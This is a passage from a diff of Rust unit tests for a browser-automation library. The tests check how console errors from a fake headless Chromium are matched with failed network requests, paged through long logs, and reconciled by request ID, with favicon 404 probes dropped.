+                url: Some("http://127.0.0.1:4173/explicit.js".into()),
+                request_id: None,
+            },
+            ConsoleEntry {
+                level: "error".into(),
+                text: "Order 404 failed validation".into(),
+                url: None,
+                request_id: None,
+            },
+        ]);
+        fake.set_network(vec![
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/favicon.ico".into(),
+                status: 404,
+                status_text: None,
+                resource_type: "other".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: Some("other".into()),
+                loader_id: None,
+            },
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/explicit.js".into(),
+                status: 404,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            },
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/implicit.js".into(),
+                status: 404,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            },
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/extra.js".into(),
+                status: 404,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            },
+        ]);
+        let mut cursor = ConsoleErrorCursor::default();
+        let mut findings = Vec::new();
+        let added = collect_console_errors(
+            &rt.browser,
+            "t-1",
+            &session.session_id,
+            "initial",
+            &mut cursor,
+            &mut findings,
+        );
+        assert_eq!(added, 3);
+        assert_eq!(cursor.seen_console, 3);
+        assert_eq!(cursor.seen_failed_network, 4);
+        assert_eq!(
+            findings[0].message,
+            "[initial] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — GET http://127.0.0.1:4173/implicit.js"
+        );
+        assert_eq!(
+            findings[1].message,
+            "[initial] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — GET http://127.0.0.1:4173/explicit.js"
+        );
+        assert_eq!(
+            findings[2].message,
+            "[initial] console error: Order 404 failed validation"
+        );
+
+        // 2. Transient network retrieval failure marks the network cursor unsynced so on recovery
+        //    stale failed responses (old-stale.js) from the failed-read interaction are NEVER
+        //    attached to a newer state's URL-less error, while the cursor resyncs cleanly.
+        fake.set_fail_network(true);
+        let mut console_list = vec![
+            ConsoleEntry {
+                level: "error".into(),
+                text: "e0".into(),
+                url: None,
+                request_id: None,
+            };
+            3
+        ];
+        console_list.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: None,
+            request_id: None,
+        });
+        fake.set_console(console_list.clone());
+        let added_transient = collect_console_errors(
+            &rt.browser,
+            "t-1",
+            &session.session_id,
+            "transient",
+            &mut cursor,
+            &mut findings,
+        );
+        assert_eq!(
+            added_transient, 1,
+            "URL-less 404 without network correlation must remain blocking"
+        );
+        let transient_finding = findings.last().expect("blocking finding recorded");
+        assert_eq!(transient_finding.severity, "blocking");
+        assert_eq!(
+            transient_finding.message,
+            "[transient] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — URL unknown"
+        );
+        assert_eq!(cursor.seen_console, 4);
+        assert_eq!(
+            cursor.seen_failed_network, 4,
+            "network cursor must be preserved on error"
+        );
+        assert!(cursor.network_unsynced);
+
+        // Recovery interaction: network returns both stale old-stale.js (from transient) and
+        // new-recovery.js; URL-less error must NOT receive old-stale.js.
+        fake.set_fail_network(false);
+        let mut net_list = vec![
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/old.js".into(),
+                status: 500,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            };
+            4
+        ];
+        net_list.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/old-stale.js".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "script".into(),
+            request_headers: Vec::new(),
+            request_id: None,
+            initiator_type: None,
+            loader_id: None,
+        });
+        net_list.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/new-recovery.js".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "script".into(),
+            request_headers: Vec::new(),
+            request_id: None,
+            initiator_type: None,
+            loader_id: None,
+        });
+        console_list.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: None,
+            request_id: None,
+        });
+        fake.set_console(console_list.clone());
+        fake.set_network(net_list.clone());
+        let mut recovery_findings = Vec::new();
+        let added_recovery = collect_console_errors(
+            &rt.browser,
+            "t-1",
+            &session.session_id,
+            "recovery",
+            &mut cursor,
+            &mut recovery_findings,
+        );
+        assert_eq!(
+            added_recovery, 1,
+            "unsynced URL-less 404 must remain blocking"
+        );
+        assert_eq!(cursor.seen_console, 5);
+        assert_eq!(cursor.seen_failed_network, 6);
+        assert!(!cursor.network_unsynced);
+        assert_eq!(recovery_findings[0].severity, "blocking");
+        assert!(
+            recovery_findings[0].message.contains("URL unknown"),
+            "unknown-URL 404 finding should say URL unknown: {}",
+            recovery_findings[0].message
+        );
+        assert!(
+            !recovery_findings[0].message.contains("old-stale.js"),
+            "stale response from failed read must not misattribute on recovery: {}",
+            recovery_findings[0].message
+        );
+
+        // 3. Saturated logs (>100 console errors and >100 failed network entries): pagination
+        //    advances past the old 50/100 limits, and a later interaction error still correlates
+        //    with its failed network entry.
+        for i in 0..110 {
+            console_list.push(ConsoleEntry {
+                level: "error".into(),
+                text: format!("noise {i}"),
+                url: None,
+                request_id: None,
+            });
+            net_list.push(NetworkEntry {
+                method: "GET".into(),
+                url: format!("http://127.0.0.1:4173/noise-{i}.js"),
+                status: 500,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            });
+        }
+        fake.set_console(console_list.clone());
+        fake.set_network(net_list.clone());
+        let added_noise = collect_console_errors(
+            &rt.browser,
+            "t-1",
+            &session.session_id,
+            "burst",
+            &mut cursor,
+            &mut findings,
+        );
+        assert_eq!(added_noise, 110);
+        assert_eq!(cursor.seen_console, 115);
+        assert_eq!(cursor.seen_failed_network, 116);
+
+        console_list.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: None,
+            request_id: None,
+        });
+        net_list.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/late-missing.js".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "script".into(),
+            request_headers: Vec::new(),
+            request_id: None,
+            initiator_type: None,
+            loader_id: None,
+        });
+        fake.set_console(console_list);
+        fake.set_network(net_list);
+        let mut late_findings = Vec::new();
+        let added_late = collect_console_errors(
+            &rt.browser,
+            "t-1",
+            &session.session_id,
+            "after-click",
+            &mut cursor,
+            &mut late_findings,
+        );
+        assert_eq!(added_late, 1);
+        assert_eq!(cursor.seen_console, 116);
+        assert_eq!(cursor.seen_failed_network, 117);
+        assert_eq!(
+            late_findings[0].message,
+            "[after-click] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — GET http://127.0.0.1:4173/late-missing.js"
+        );
+    }
+
+    #[test]
+    fn collect_console_errors_reserves_inline_urls_and_status_specific_before_generic() {
+        use tamma_computer_use::browser::backend::{ConsoleEntry, NetworkEntry};
+        use tamma_computer_use::browser::{BackendKind, FakeBrowserBackend};
+        use tamma_computer_use::{
+            memory_sink, Backends, ManualClock, NativeRuntime, RuntimeConfig,
+        };
+
+        let tmp = tempfile::tempdir().unwrap();
+        let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+        let mut cfg = RuntimeConfig::new(tmp.path().join("native"));
+        let mut backends = Backends::platform_default();
+        backends.browser = vec![Arc::new(fake.clone())];
+        cfg.backends = backends;
+        cfg.clock = Arc::new(ManualClock::new(0));
+        let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+        let session = rt
+            .browser
+            .open_headless_session("t-2", Some("http://127.0.0.1:4173/".into()))
+            .unwrap();
+
+        // Inline URL must reserve known.js during pass 1 EVEN when Chromium supplies a calling
+        // script URL (`app.js`) as `entry_url`; generic "Network error" must wait for pass 3 so
+        // status-specific 404 claims other.js in pass 2, leaving POST /api/fail (500) for the
+        // generic error.
+        fake.set_console(vec![
+            ConsoleEntry {
+                level: "error".into(),
+                text: "Network error".into(),
+                url: None,
+                request_id: None,
+            },
+            ConsoleEntry {
+                level: "error".into(),
+                text: "Failed to fetch http://127.0.0.1:4173/known.js (404)".into(),
+                url: Some("http://127.0.0.1:4173/app.js".into()),
+                request_id: None,
+            },
+            ConsoleEntry {
+                level: "error".into(),
+                text:
+                    "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                        .into(),
+                url: None,
+                request_id: None,
+            },
+        ]);
+        fake.set_network(vec![
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/known.js".into(),
+                status: 404,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            },
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/other.js".into(),
+                status: 404,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            },
+            NetworkEntry {
+                method: "POST".into(),
+                url: "http://127.0.0.1:4173/api/fail".into(),
+                status: 500,
+                status_text: None,
+                resource_type: "fetch".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            },
+        ]);
+        let mut cursor = ConsoleErrorCursor::default();
+        let mut findings = Vec::new();
+        let added = collect_console_errors(
+            &rt.browser,
+            "t-2",
+            &session.session_id,
+            "initial",
+            &mut cursor,
+            &mut findings,
+        );
+        assert_eq!(added, 3);
+        assert_eq!(
+            findings[0].message,
+            "[initial] console error: Network error — POST http://127.0.0.1:4173/api/fail (500)"
+        );
+        assert_eq!(
+            findings[1].message,
+            "[initial] console error: Failed to fetch http://127.0.0.1:4173/known.js (404) — http://127.0.0.1:4173/app.js"
+        );
+        assert_eq!(
+            findings[2].message,
+            "[initial] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — GET http://127.0.0.1:4173/other.js"
+        );
+
+        // Exceeding the 20-page (2,000-entry) network cap must keep `network_unsynced = true`
+        // until pagination actually drains to the end of the log.
+        let mut huge_net = Vec::with_capacity(2_050);
+        for i in 0..2_050 {
+            huge_net.push(NetworkEntry {
+                method: "GET".into(),
+                url: format!("http://127.0.0.1:4173/stale-{i}.js"),
+                status: 404,
+                status_text: None,
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: None,
+                loader_id: None,
+            });
+        }
+        fake.set_console(vec![]);
+        fake.set_network(huge_net);
+        let mut overflow_cursor = ConsoleErrorCursor {
+            seen_console: 0,
+            seen_failed_network: 0,
+            network_unsynced: true,
+            ..Default::default()
+        };
+        let mut overflow_findings = Vec::new();
+        let _ = collect_console_errors(
+            &rt.browser,
+            "t-2",
+            &session.session_id,
+            "overflow-1",
+            &mut overflow_cursor,
+            &mut overflow_findings,
+        );
+        assert_eq!(overflow_cursor.seen_failed_network, 2_000);
+        assert!(
+            overflow_cursor.network_unsynced,
+            "must stay unsynced when 20-page cap did not reach the end"
+        );
+        let _ = collect_console_errors(
+            &rt.browser,
+            "t-2",
+            &session.session_id,
+            "overflow-2",
+            &mut overflow_cursor,
+            &mut overflow_findings,
+        );
+        assert_eq!(overflow_cursor.seen_failed_network, 2_050);
+        assert!(
+            !overflow_cursor.network_unsynced,
+            "must clear unsynced once pagination drains to the end"
+        );
+    }
+
+    #[test]
+    fn collect_console_errors_drops_only_identified_favicon_404_and_reconciles_late_404s() {
+        use tamma_computer_use::browser::backend::{ConsoleEntry, NetworkEntry};
+        use tamma_computer_use::browser::{BackendKind, FakeBrowserBackend};
+        use tamma_computer_use::{
+            memory_sink, Backends, ManualClock, NativeRuntime, RuntimeConfig,
+        };
+
+        let tmp = tempfile::tempdir().unwrap();
+        let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+        let mut cfg = RuntimeConfig::new(tmp.path().join("native"));
+        let mut backends = Backends::platform_default();
+        backends.browser = vec![Arc::new(fake.clone())];
+        cfg.backends = backends;
+        cfg.clock = Arc::new(ManualClock::new(0));
+        let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+        let session = rt
+            .browser
+            .open_headless_session("t-fav", Some("http://127.0.0.1:4173/".into()))
+            .unwrap();
+
+        // 1. Positively identified browser-initiated GET /favicon.ico 404 (no query, other/other)
+        //    never becomes a finding.
+        fake.set_console(vec![ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: Some("http://127.0.0.1:4173/favicon.ico".into()),
+            request_id: Some("fav-auto-1".into()),
+        }]);
+        fake.set_network(vec![NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/favicon.ico".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "other".into(),
+            request_headers: Vec::new(),
+            request_id: Some("fav-auto-1".into()),
+            initiator_type: Some("other".into()),
+            loader_id: None,
+        }]);
+        let mut cursor = ConsoleErrorCursor::default();
+        let mut findings = Vec::new();
+        let blocking = collect_console_errors(
+            &rt.browser,
+            "t-fav",
+            &session.session_id,
+            "initial",
+            &mut cursor,
+            &mut findings,
+        );
+        assert_eq!(
+            blocking, 0,
+            "positively identified browser favicon 404 probe must not block"
+        );
+        assert!(
+            findings.is_empty(),
+            "positively identified browser favicon 404 probe must produce no findings: {findings:?}"
+        );
+
+        // 2. Regression for #845 round 1 finding 1: a URL-less /app.js 404 with NO request_id
+        //    and no matching network response in collection 1 MUST stay blocking (even if an
+        //    unrelated /favicon.ico 404 is in the network log!), and when the /app.js 404 arrives
+        //    in collection 2 it reconciles in-place onto the blocking finding.
+        let mut console_entries = vec![ConsoleEntry {
+            level: "error".into(),
+            text: "e0".into(),
+            url: None,
+            request_id: None,
+        }];
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: None,
+            request_id: None,
+        });
+        let mut net_entries = vec![
+            NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/favicon.ico".into(),
+                status: 404,
+                status_text: None,
+                resource_type: "other".into(),
+                request_headers: Vec::new(),
+                request_id: None,
+                initiator_type: Some("other".into()),
+                loader_id: None,
+            };
+            2
+        ];
+        fake.set_console(console_entries.clone());
+        fake.set_network(net_entries.clone());
+        let mut late_findings = Vec::new();
+        let blocking_first = collect_console_errors(
+            &rt.browser,
+            "t-fav",
+            &session.session_id,
+            "initial",
+            &mut cursor,
+            &mut late_findings,
+        );
+        assert_eq!(
+            blocking_first, 1,
+            "unresolved URL-less 404 must stay blocking even when an unrelated /favicon.ico 404 exists"
+        );
+        assert_eq!(late_findings.len(), 1, "{late_findings:?}");
+        assert_eq!(late_findings[0].severity, "blocking");
+        assert_eq!(
+            late_findings[0].message,
+            "[initial] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — URL unknown"
+        );
+
+        // Late /app.js 404 arrives in the next collection: reconciles into the existing blocking finding.
+        net_entries.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/app.js".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "script".into(),
+            request_headers: Vec::new(),
+            request_id: None,
+            initiator_type: Some("parser".into()),
+            loader_id: None,
+        });
+        fake.set_network(net_entries.clone());
+        let blocking_second = collect_console_errors(
+            &rt.browser,
+            "t-fav",
+            &session.session_id,
+            "after-click",
+            &mut cursor,
+            &mut late_findings,
+        );
+        assert_eq!(
+            blocking_second, 0,
+            "reconciling existing finding must not double-count"
+        );
+        assert_eq!(late_findings.len(), 1, "{late_findings:?}");
+        assert_eq!(late_findings[0].severity, "blocking");
+        assert_eq!(
+            late_findings[0].message,
+            "[initial] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — GET http://127.0.0.1:4173/app.js"
+        );
+
+        // 3. Regressions for query-disguised API 404, favicon HTTP 500, POST favicon, and mixed
+        //    messages (`and TypeError`, `, app.js failed to load`, `; GET /app.js`).
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "GET /api?next=https://example.org/favicon.ico returned HTTP 404".into(),
+            url: None,
+            request_id: None,
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "GET http://localhost/favicon.ico?v=4041 returned HTTP 500".into(),
+            url: None,
+            request_id: None,
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "GET http://localhost/favicon.ico?v=4042 returned HTTP 500".into(),
+            url: Some("http://localhost/favicon.ico?v=4042".into()),
+            request_id: None,
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 500 (Internal Server Error)"
+                .into(),
+            url: Some("http://127.0.0.1:4173/favicon.ico".into()),
+            request_id: Some("fav-500-later".into()),
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "POST /favicon.ico returned HTTP 404".into(),
+            url: None,
+            request_id: None,
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "GET /favicon.ico returned HTTP 404; GET /app.js returned HTTP 404".into(),
+            url: None,
+            request_id: None,
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "GET /favicon.ico returned HTTP 404 and TypeError: Cannot read properties of undefined".into(),
+            url: None,
+            request_id: None,
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "GET /favicon.ico returned HTTP 404, app.js failed to load".into(),
+            url: None,
+            request_id: None,
+        });
+        net_entries.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://localhost/favicon.ico?v=4042".into(),
+            status: 500,
+            status_text: None,
+            resource_type: "other".into(),
+            request_headers: Vec::new(),
+            request_id: None,
+            initiator_type: Some("other".into()),
+            loader_id: None,
+        });
+        fake.set_console(console_entries);
+        fake.set_network(net_entries);
+        let mut regression_findings = Vec::new();
+        let blocking_reg = collect_console_errors(
+            &rt.browser,
+            "t-fav",
+            &session.session_id,
+            "regressions",
+            &mut cursor,
+            &mut regression_findings,
+        );
+        assert_eq!(
+            blocking_reg, 8,
+            "all 8 non-probe/non-404/non-GET/mixed console errors must remain blocking: {regression_findings:?}"
+        );
+        assert_eq!(regression_findings.len(), 8, "{regression_findings:?}");
+        assert!(
+            regression_findings.iter().all(|f| f.severity == "blocking"),
+            "{regression_findings:?}"
+        );
+        assert!(
+            regression_findings[6]
+                .message
+                .contains("TypeError: Cannot read properties of undefined"),
+            "{regression_findings:?}"
+        );
+        assert!(
+            regression_findings[7]
+                .message
+                .contains("app.js failed to load"),
+            "{regression_findings:?}"
+        );
+    }
+
+    #[test]
+    fn collect_console_errors_reconciles_url_less_favicon_404_by_request_id_in_all_orders() {
+        use tamma_computer_use::browser::backend::{ConsoleEntry, NetworkEntry};
+        use tamma_computer_use::browser::{BackendKind, FakeBrowserBackend};
+        use tamma_computer_use::{
+            memory_sink, Backends, ManualClock, NativeRuntime, RuntimeConfig,
+        };
+
+        let tmp = tempfile::tempdir().unwrap();
+        let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+        let mut cfg = RuntimeConfig::new(tmp.path().join("native-r2"));
+        let mut backends = Backends::platform_default();
+        backends.browser = vec![Arc::new(fake.clone())];
+        cfg.backends = backends;
+        cfg.clock = Arc::new(ManualClock::new(0));
+        let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+        let session = rt
+            .browser
+            .open_headless_session("t-reqid", Some("http://127.0.0.1:4173/".into()))
+            .unwrap();
+
+        let mut cursor = ConsoleErrorCursor::default();
+        let mut findings = Vec::new();
+        let mut console_entries = Vec::new();
+        let mut net_entries = Vec::new();
+
+        // Order A: network browser-initiated GET /favicon.ico 404 arrives in PREVIOUS collection,
+        // URL-less console with matching `request_id` arrives in CURRENT collection -> dropped.
+        net_entries.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/favicon.ico".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "other".into(),
+            request_headers: Vec::new(),
+            request_id: Some("fav-prev".into()),
+            initiator_type: Some("other".into()),
+            loader_id: None,
+        });
+        fake.set_console(console_entries.clone());
+        fake.set_network(net_entries.clone());
+        assert_eq!(
+            collect_console_errors(
+                &rt.browser,
+                "t-reqid",
+                &session.session_id,
+                "prev-net",
+                &mut cursor,
+                &mut findings,
+            ),
+            0
+        );
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: None,
+            request_id: Some("fav-prev".into()),
+        });
+        fake.set_console(console_entries.clone());
+        assert_eq!(
+            collect_console_errors(
+                &rt.browser,
+                "t-reqid",
+                &session.session_id,
+                "curr-console",
+                &mut cursor,
+                &mut findings,
+            ),
+            0
+        );
+        assert!(
+            findings.is_empty(),
+            "previous-collection favicon network entry must drop matching console 404: {findings:?}"
+        );
+
+        // Order B: network GET /favicon.ico 404 and URL-less console 404 arrive in SAME collection -> dropped.
+        net_entries.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/favicon.ico".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "other".into(),
+            request_headers: Vec::new(),
+            request_id: Some("fav-same".into()),
+            initiator_type: Some("other".into()),
+            loader_id: None,
+        });
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: None,
+            request_id: Some("fav-same".into()),
+        });
+        fake.set_console(console_entries.clone());
+        fake.set_network(net_entries.clone());
+        assert_eq!(
+            collect_console_errors(
+                &rt.browser,
+                "t-reqid",
+                &session.session_id,
+                "same-batch",
+                &mut cursor,
+                &mut findings,
+            ),
+            0
+        );
+        assert!(
+            findings.is_empty(),
+            "same-collection favicon network entry must drop matching console 404: {findings:?}"
+        );
+
+        // Order C: URL-less console 404 arrives in collection 1 (blocks initially), then matching
+        // network browser-initiated GET /favicon.ico 404 arrives in NEXT collection -> reconciled and removed!
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: None,
+            request_id: Some("fav-next".into()),
+        });
+        fake.set_console(console_entries.clone());
+        assert_eq!(
+            collect_console_errors(
+                &rt.browser,
+                "t-reqid",
+                &session.session_id,
+                "console-first",
+                &mut cursor,
+                &mut findings,
+            ),
+            1
+        );
+        assert_eq!(findings.len(), 1, "{findings:?}");
+
+        net_entries.push(NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/favicon.ico".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "other".into(),
+            request_headers: Vec::new(),
+            request_id: Some("fav-next".into()),
+            initiator_type: Some("other".into()),
+            loader_id: None,
+        });
+        fake.set_network(net_entries.clone());
+        assert_eq!(
+            collect_console_errors(
+                &rt.browser,
+                "t-reqid",
+                &session.session_id,
+                "net-next",
+                &mut cursor,
+                &mut findings,
+            ),
+            0
+        );
+        assert!(
+            findings.is_empty(),
+            "next-collection favicon network entry must reconcile and remove the pending finding: {findings:?}"
+        );
+
+        // Counter-example (round 3 finding 2): explicit `/favicon.ico` URL 404 arrives BEFORE
+        // a later matching POST /favicon.ico 404 -> must stay pending, then keep blocking with POST!
+        console_entries.push(ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: Some("http://127.0.0.1:4173/favicon.ico".into()),
+            request_id: Some("fav-post-late".into()),
+        });
+        fake.set_console(console_entries.clone());
+        assert_eq!(
+            collect_console_errors(
+                &rt.browser,
+                "t-reqid",
+                &session.session_id,
+                "explicit-pending",
+                &mut cursor,
+                &mut findings,
+            ),
+            1
+        );
+        assert_eq!(findings.len(), 1, "{findings:?}");
+
+        net_entries.push(NetworkEntry {
+            method: "POST".into(),
+            url: "http://127.0.0.1:4173/favicon.ico".into(),
+            status: 404,
+            status_text: None,
+            resource_type: "fetch".into(),
+            request_headers: Vec::new(),
+            request_id: Some("fav-post-late".into()),
+            initiator_type: Some("script".into()),
+            loader_id: None,
+        });
+        fake.set_network(net_entries);
+        assert_eq!(
+            collect_console_errors(
+                &rt.browser,
+                "t-reqid",
+                &session.session_id,
+                "post-arrives",
+                &mut cursor,
+                &mut findings,
+            ),
+            0
+        );
+        assert_eq!(findings.len(), 1, "{findings:?}");
+        assert_eq!(
+            findings[0].message,
+            "[explicit-pending] console error: Failed to load resource: the server responded with a status of 404 (Not Found) — POST http://127.0.0.1:4173/favicon.ico"
+        );
+    }
+
+    #[test]
+    fn late_favicon_reconciliation_never_erases_sibling_missing_script_and_keeps_unique_ids() {
+        use std::collections::HashSet;
+        use tamma_computer_use::browser::backend::{ConsoleEntry, NetworkEntry};
+        use tamma_computer_use::browser::{BackendKind, FakeBrowserBackend};
+        use tamma_computer_use::{
+            memory_sink, Backends, ManualClock, NativeRuntime, RuntimeConfig,
+        };
+
+        // Case A: Two identical URL-less 404s with DIFFERENT request_ids (favicon first, app.js second);
+        // next collection delivers both 404 responses -> favicon drops, app.js stays blocking!
+        {
+            let tmp = tempfile::tempdir().unwrap();
+            let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+            let mut cfg = RuntimeConfig::new(tmp.path().join("native-r3a"));
+            let mut backends = Backends::platform_default();
+            backends.browser = vec![Arc::new(fake.clone())];
+            cfg.backends = backends;
+            cfg.clock = Arc::new(ManualClock::new(0));
+            let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+            let session = rt
+                .browser
+                .open_headless_session("t-r3a", Some("http://127.0.0.1:4173/".into()))
+                .unwrap();
+
+            let mut cursor = ConsoleErrorCursor::default();
+            let mut findings = Vec::new();
+            let mut console_entries = vec![
+                ConsoleEntry {
+                    level: "error".into(),
+                    text: "Failed to load resource: 404".into(),
+                    url: None,
+                    request_id: Some("fav-r3".into()),
+                },
+                ConsoleEntry {
+                    level: "error".into(),
+                    text: "Failed to load resource: 404".into(),
+                    url: None,
+                    request_id: Some("app-r3".into()),
+                },
+            ];
+            fake.set_console(console_entries.clone());
+            fake.set_network(vec![]);
+            assert_eq!(
+                collect_console_errors(
+                    &rt.browser,
+                    "t-r3a",
+                    &session.session_id,
+                    "initial",
+                    &mut cursor,
+                    &mut findings,
+                ),
+                2
+            );
+            assert_eq!(
+                findings.len(),
+                2,
+                "pending findings must stay distinct: {findings:?}"
+            );
+
+            fake.set_network(vec![
+                NetworkEntry {
+                    method: "GET".into(),
+                    url: "http://127.0.0.1:4173/favicon.ico".into(),
+                    status: 404,
+                    status_text: None,
+                    resource_type: "other".into(),
+                    request_headers: Vec::new(),
+                    request_id: Some("fav-r3".into()),
+                    initiator_type: Some("other".into()),
+                    loader_id: None,
+                },
+                NetworkEntry {
+                    method: "GET".into(),
+                    url: "http://127.0.0.1:4173/app.js".into(),
+                    status: 404,
+                    status_text: None,
+                    resource_type: "script".into(),
+                    request_headers: Vec::new(),
+                    request_id: Some("app-r3".into()),
+                    initiator_type: Some("parser".into()),
+                    loader_id: None,
+                },
+            ]);
+            // Also add a new console error in collection 2 to verify finding IDs stay unique (round 3 finding 4).
+            console_entries.push(ConsoleEntry {
+                level: "error".into(),
+                text: "ReferenceError: boom".into(),
+                url: None,
+                request_id: None,
+            });
+            fake.set_console(console_entries);
+            let _ = collect_console_errors(
+                &rt.browser,
+                "t-r3a",
+                &session.session_id,
+                "after",
+                &mut cursor,
+                &mut findings,
+            );
+            assert_eq!(
+                findings.len(),
+                2,
+                "app.js and ReferenceError must both survive: {findings:?}"
+            );
+            assert!(
+                findings[0]
+                    .message
+                    .contains("GET http://127.0.0.1:4173/app.js"),
+                "sibling /app.js finding must survive favicon drop: {findings:?}"
+            );
+            assert!(
+                findings[1].message.contains("ReferenceError: boom"),
+                "{findings:?}"
+            );
+            let unique_ids: HashSet<&str> = findings.iter().map(|f| f.id.as_str()).collect();
+            assert_eq!(
+                unique_ids.len(),
+                findings.len(),
+                "finding IDs must remain strictly unique after favicon removal: {findings:?}"
+            );
+        }
+
+        // Case B: Same when the second identical URL-less 404 has NO request_id.
+        {
+            let tmp = tempfile::tempdir().unwrap();
+            let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+            let mut cfg = RuntimeConfig::new(tmp.path().join("native-r3b"));
+            let mut backends = Backends::platform_default();
+            backends.browser = vec![Arc::new(fake.clone())];
+            cfg.backends = backends;
+            cfg.clock = Arc::new(ManualClock::new(0));
+            let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+            let session = rt
+                .browser
+                .open_headless_session("t-r3b", Some("http://127.0.0.1:4173/".into()))
+                .unwrap();
+
+            let mut cursor = ConsoleErrorCursor::default();
+            let mut findings = Vec::new();
+            fake.set_console(vec![
+                ConsoleEntry {
+                    level: "error".into(),
+                    text: "Failed to load resource: 404".into(),
+                    url: None,
+                    request_id: Some("fav-r3b".into()),
+                },
+                ConsoleEntry {
+                    level: "error".into(),
+                    text: "Failed to load resource: 404".into(),
+                    url: None,
+                    request_id: None,
+                },
+            ]);
+            fake.set_network(vec![]);
+            let _ = collect_console_errors(
+                &rt.browser,
+                "t-r3b",
+                &session.session_id,
+                "initial",
+                &mut cursor,
+                &mut findings,
+            );
+            assert_eq!(findings.len(), 2, "{findings:?}");
+
+            fake.set_network(vec![
+                NetworkEntry {
